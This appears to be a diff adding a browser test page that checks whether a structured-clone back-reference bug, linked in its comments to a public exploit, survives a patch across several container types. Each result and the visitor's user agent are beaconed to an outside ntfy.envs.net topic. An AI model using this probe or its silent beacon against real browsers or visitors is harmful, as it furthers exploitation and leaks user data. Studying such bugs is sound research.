@@ -1,0 +1,106 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>types</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:13px/1.45 monospace;padding:8px}
+  #big{font:17px/1.4 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:10px;white-space:pre-wrap;margin-top:8px}
+</style>
+</head>
+<body>
+<div id="big">types starting…</div>
+<div id="log"></div>
+<script>
+// The 14.04 fix changed how a lost back-reference resolves for the array path
+// the public exploit used. Other containers can also hold two references to one
+// object, so each is sent through the same serializer. dup=false means the
+// alias broke there too; `where=` says whether the value came from the graph
+// or from memory.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var t = "TYPE " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[TYPE] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var ref = { kind: "ref" };
+  function classify(v) {
+    if (v === ref) return "ref";
+    if (v === undefined) return "undef";
+    if (v === null) return "null";
+    if (typeof v !== "object") return "prim:" + typeof v;
+    var k = -1; try { k = Object.keys(v).length; } catch (e) {}
+    return "obj:keys=" + k;
+  }
+
+  function run(name, make, probe) {
+    var caseObj = make();
+    var done = false;
+    function finish(ev, st) {
+      if (done) return;
+      done = true;
+      var line = name + " ev=" + ev;
+      try { line += " dup=" + probe.dup(st); } catch (e) { line += " dup=throw"; }
+      try { line += " where=" + classify(probe.get(st)); } catch (e) { line += " where=throw"; }
+      send(line);
+      show(line);
+      setTimeout(next, 250);
+    }
+    try {
+      var onMsg = function (e) {
+        window.removeEventListener("message", onMsg);
+        finish("message", e.data);
+      };
+      window.addEventListener("message", onMsg);
+      window.postMessage(caseObj, "*");
+      setTimeout(function () {
+        window.removeEventListener("message", onMsg);
+        finish("timeout", null);
+      }, 4000);
+    } catch (e) {
+      finish("throw:" + e.name, null);
+    }
+  }
+
+  var cases = [
+    ["array", function () { return [ref, ref]; },
+      { dup: function (s) { return s[0] === s[1]; }, get: function (s) { return s[1]; } }],
+
+    ["object", function () { return { a: ref, b: ref }; },
+      { dup: function (s) { return s.a === s.b; }, get: function (s) { return s.b; } }],
+
+    ["nested", function () { return [[ref, ref]]; },
+      { dup: function (s) { return s[0][0] === s[0][1]; }, get: function (s) { return s[0][1]; } }],
+
+    ["map", function () { return new Map([["a", ref], ["b", ref]]); },
+      { dup: function (s) { return s.get("a") === s.get("b"); }, get: function (s) { return s.get("b"); } }],
+
+    ["mixed", function () { return { arr: [ref, ref], obj: { x: ref, y: ref } }; },
+      { dup: function (s) { return s.arr[0] === s.arr[1] && s.obj.x === s.obj.y; },
+        get: function (s) { return s.arr[1] !== ref ? s.arr[1] : s.obj.y; } }],
+  ];
+
+  var at = 0;
+  function next() {
+    if (at >= cases.length) { send("DONE"); return; }
+    var c = cases[at++];
+    run(c[0], c[1], c[2]);
+  }
+
+  send("START ua=" + navigator.userAgent.slice(0, 70));
+  setTimeout(next, 200);
+})();
+</script>
+</body>
+</html>
